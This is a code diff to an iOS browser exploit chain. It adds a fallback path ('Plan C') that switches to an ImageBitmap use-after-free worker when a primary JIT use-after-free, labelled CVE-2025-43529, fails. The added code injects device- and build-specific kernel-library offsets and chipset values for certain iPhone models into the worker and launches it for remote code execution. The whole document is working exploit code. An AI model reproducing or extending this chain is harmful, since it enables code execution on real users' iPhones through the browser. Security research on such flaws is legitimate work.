@@ -182,6 +182,97 @@ function patchRceSource(src) {
     return src;
 }
 
+// --- Plan C: fallback to ImageBitmap UAF (rce_worker_18.6.js) when CVE-2025-43529 fails ---
+// rce_worker_18.6.js uses a completely different exploit class (GC/ImageBitmap UAF)
+// that does not depend on JIT tier-up speed. If the primary UAF never triggers,
+// we build a patched copy of rce_worker_18.6.js with 22C152 offset entries injected
+// and run it as a second worker.
+function buildFallbackWorkerSource(rceModuleSrc) {
+    var workerSrc = getJS('rce_worker_18.6.js');
+    if (!workerSrc) return '';
+
+    // Extract 22C152 offset blocks from the already-loaded rce_module.js source
+    function extractBlock(src, key) {
+        var i = src.indexOf('"' + key + '"');
+        if (i === -1) return '';
+        var depth = 0, j = src.indexOf('{', i);
+        for (; j < src.length; j++) {
+            if (src[j] === '{') depth++;
+            else if (src[j] === '}') { depth--; if (depth === 0) break; }
+        }
+        return src.substring(i, j + 1);
+    }
+
+    var block13 = extractBlock(rceModuleSrc, 'iPhone13,1_22C152');
+    var block14 = extractBlock(rceModuleSrc, 'iPhone14,2_22C152');
+    if (!block13 || !block14) {
+        print('WARN: fallback worker — could not extract 22C152 offsets from rce_module.js', true);
+        return '';
+    }
+
+    // 1. Inject '18,2' entry into linkedit_to_device
+    var linkeditPatch = "'18,2': {\n    [0x272f6c000n]: \"iPhone14,2_22C152\",\n    [0x272118000n]: \"iPhone13,1_22C152\"\n},";
+    workerSrc = workerSrc.replace(
+        /linkedit_to_device\s*=\s*\{/,
+        function(m) { return m + '\n' + linkeditPatch; }
+    );
+
+    // 2. Inject 22C152 offset blocks into rce_offsets
+    workerSrc = workerSrc.replace(
+        /rce_offsets\s*=\s*\{/,
+        function(m) { return m + '\n' + block13 + ',\n' + block14 + ','; }
+    );
+
+    // 3. Inject device_chipset entries
+    var chipsetPatch = '"iPhone13,1_22C152": "43ba9900ff2fc7d9d32072540b2cab12",\n"iPhone14,2_22C152": "c90776dbac058ed6957f476e287867f8",';
+    workerSrc = workerSrc.replace(
+        /device_chipset\s*=\s*\{/,
+        function(m) { return m + '\n' + chipsetPatch; }
+    );
+
+    // 4. Inject pthread_create_auth_stubs_offset and pthread_create_offset for 18,2
+    workerSrc = workerSrc.replace(
+        /const pthread_create_auth_stubs_offset\s*=\s*\{/,
+        function(m) { return m + "\n'18,2': 0x177d640n,"; }
+    );
+    workerSrc = workerSrc.replace(
+        /const pthread_create_offset\s*=\s*\{/,
+        function(m) { return m + "\n'18,2': 0x5864n,"; }
+    );
+
+    return workerSrc;
+}
+
+function tryFallbackWorker(rceModuleSrc, randomValues, begin, origin, ios_version) {
+    reportStage('stage1', 'info', 'Primary UAF failed — trying ImageBitmap UAF fallback (Plan C)...');
+    var fallbackSrc = buildFallbackWorkerSource(rceModuleSrc);
+    if (!fallbackSrc) {
+        reportStage('stage1', 'fail', 'Fallback worker source could not be built (rce_worker_18.6.js or 22C152 offsets missing).');
+        return;
+    }
+    // Apply the same URL normalization patch as the primary worker
+    fallbackSrc = fallbackSrc.replace(
+        /url\s*=\s*host\s*\+\s*"\s*\/\s*"\s*\+\s*fname\s*;/,
+        'url = host + "/" + String(fname).replace(/^\\/+/, "");'
+    );
+    var fbBlob = new Blob([fallbackSrc], { type: 'text/javascript' });
+    var fbBlobUrl = URL.createObjectURL(fbBlob);
+    var fbWorker = new Worker(fbBlobUrl);
+    fbWorker.onmessage = function(e) {
+        // The 18.6 worker posts 'prepare_dlopen_workers' when stage2 is ready
+        if (e.data && e.data.type === 'prepare_dlopen_workers') {
+            reportStage('stage2', 'ok', 'Fallback (ImageBitmap UAF) succeeded — primitives ready');
+        }
+    };
+    reportStage('stage1', 'info', 'ImageBitmap UAF fallback worker started');
+    fbWorker.postMessage({
+        type: 'stage1_rce',
+        desiredHost: localHost,
+        randomValues: randomValues,
+        SERVER_LOG: SERVER_LOG
+    });
+}
+
 let workerCode = "";
 if (is186)
     workerCode = getJS('rce_worker_18.6.js');
@@ -353,11 +444,11 @@ let workerBlobUrl = URL.createObjectURL(workerBlob);
                             print("Retrying (" + n + "/" + MAX_ATTEMPTS + ")", true);
                             return try_attempt(n + 1);
                         }
+                        // Plan C: primary UAF exhausted — try ImageBitmap UAF fallback
                         reportStage('stage1', 'fail',
                             'UAF did not trigger after ' + MAX_ATTEMPTS +
-                            ' attempts. See [stage1: diag] above: if it says the JIT IS compiling, ' +
-                            'this is probe/GC timing (keep retrying, charge >50%, close background tabs); ' +
-                            'if suppressed, exit Low Power Mode and retry.');
+                            ' attempts. Falling back to ImageBitmap UAF (Plan C)...');
+                        tryFallbackWorker(rceCode, randomValues, begin, origin, ios_version);
                     });
                 };
                 try_attempt(1).catch((e) => {
@@ -369,6 +460,8 @@ let workerBlobUrl = URL.createObjectURL(workerBlob);
                         (usingFallback ? ' (fallback offsets from ' + FALLBACK_FROM + ' may not match this build — add real 22C152 offsets)' :
                             (versionKey && SUPPORTED.indexOf(versionKey) === -1 ?
                                 ' (most likely: no offsets for iOS ' + versionKey + ' — update iOS to 18.4+)' : '')));
+                    // Plan C: exception in primary UAF — try ImageBitmap UAF fallback
+                    tryFallbackWorker(rceCode, randomValues, begin, origin, ios_version);
                 });
             }
         } catch (e) {
